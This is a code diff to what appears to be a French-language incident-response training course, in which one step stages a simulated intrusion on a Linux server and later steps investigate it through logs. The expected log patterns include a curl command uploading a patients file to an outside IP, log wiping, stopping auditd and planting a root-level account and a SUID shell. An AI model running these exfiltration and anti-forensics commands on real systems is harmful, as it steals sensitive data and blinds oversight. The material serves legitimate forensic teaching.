@@ -31,7 +31,7 @@ export const INCIDENT_SCENE: readonly TutorialStep[] = [
   powershell('scene-depot', 'PC-ACCUEIL', `@'
 ${INTRUDER_SCRIPT}
 '@ | ssh julien@srv-tilleuls "tr -d '\\r' > /var/tmp/.maj.sh"`, [], { advanceMs: 60_000 }),
-  powershell('scene-racine', 'PC-ACCUEIL', `ssh -t julien@srv-tilleuls "su - camille -c 'sudo bash /var/tmp/.maj.sh'"`, [/^Password: /m], { typed: STOLEN_PASSWORD, advanceMs: 1_200_000 }),
+  powershell('scene-racine', 'PC-ACCUEIL', `ssh -t julien@srv-tilleuls "su - camille -c 'sudo -S bash /var/tmp/.maj.sh'"`, [/^Password: /m, /^\[sudo\] password for camille: /m], { typed: `${STOLEN_PASSWORD}\n${STOLEN_PASSWORD}`, advanceMs: 1_200_000 }),
 ];
 
 const OPEN_ARCHIVE = `mkdir -m 700 /root/restauration
@@ -55,7 +55,7 @@ export const PART_EIGHT_STEPS: readonly TutorialStep[] = [
   linux('ch29-muet', 'SRV-TILLEULS', 'grep -c -E "julien|camille" /var/log/auth.log\nsystemctl is-active auditd', [/^0$/m, /^inactive$/m]),
   linux('ch29-coffre', 'SRV-SAUVEGARDE', 'cd /var/log/distant/srv-tilleuls\ngrep "(to " su.log\ngrep COMMAND sudo.log | tail -n 1\ngrep Accepted sshd.log | tail -n 3\ncd', [/su\[\d+\]: \(to camille\) julien on pts\/0$/m, /camille : .*COMMAND=\/usr\/bin\/bash \/var\/tmp\/\.maj\.sh$/m, /Accepted publickey for julien from 192\.168\.10\.20 /m]),
   linux('ch29-qui', 'SRV-SAUVEGARDE', 'grep "session opened for user root" /var/log/distant/srv-tilleuls/sudo.log | tail -n 1', [/by julien\(uid=1000\)$/m]),
-  linux('ch29-boite-noire', 'SRV-TILLEULS', 'ausearch -k racine -ul julien -i | grep -o "proctitle=.*" | tail -n 9', [/^proctitle=su - camille -c sudo bash \/var\/tmp\/\.maj\.sh *$/m, /^proctitle=curl -s -m 5 -T \/srv\/dossiers\/patients\.csv http:\/\/203\.0\.113\.66:8080\/ *$/m, /^proctitle=openssl enc -aes-256-cbc -pbkdf2 -k \d+ /m, /^proctitle=systemctl stop auditd *$/m]),
+  linux('ch29-boite-noire', 'SRV-TILLEULS', 'ausearch -k racine -ul julien -i | grep -o "proctitle=.*" | tail -n 9', [/^proctitle=su - camille -c sudo -S bash \/var\/tmp\/\.maj\.sh *$/m, /^proctitle=curl -s -m 5 -T \/srv\/dossiers\/patients\.csv http:\/\/203\.0\.113\.66:8080\/ *$/m, /^proctitle=openssl enc -aes-256-cbc -pbkdf2 -k \d+ /m, /^proctitle=systemctl stop auditd *$/m]),
   linux('ch29-script', 'SRV-TILLEULS', 'cat /var/tmp/.maj.sh', [/^sed -i -e \/julien\/d/m]),
   linux('ch29-uid0', 'SRV-TILLEULS', "awk -F: '$3 == 0 {print $1, $6, $7}' /etc/passwd", [/^root \/root \/bin\/bash\nsupport \/root \/bin\/bash$/m]),
   linux('ch29-suid', 'SRV-TILLEULS', 'find / -xdev -type f -perm -4000 -newer /usr/local/sbin/sauvegarde -ls\nls -l /bin/bash', [/-rwsr-xr-x .*\/usr\/local\/bin\/\.maj$/m]),
